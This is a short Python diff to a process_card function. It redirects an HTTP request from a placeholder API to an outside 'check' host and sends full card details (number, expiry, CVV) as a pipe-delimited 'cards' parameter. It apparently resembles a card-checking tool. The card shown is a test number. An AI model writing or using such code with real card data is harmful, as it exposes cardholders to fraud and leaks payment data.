@@ -405,10 +405,10 @@ async def process_card(data, card):
     try:
         async with aiohttp.ClientSession() as session:
             async with session.get(
-                "https://api.example.com/check",
+                "https://www.dorkill.com/api/check",
                 params={
-                    "key": API_KEY,
-                    "identifier": identifier
+                    "key": api_key,
+                    "cards": "4242424242424242|12|2025|123"
                 },
                 headers={"Accept": "application/json"}
             ) as response:
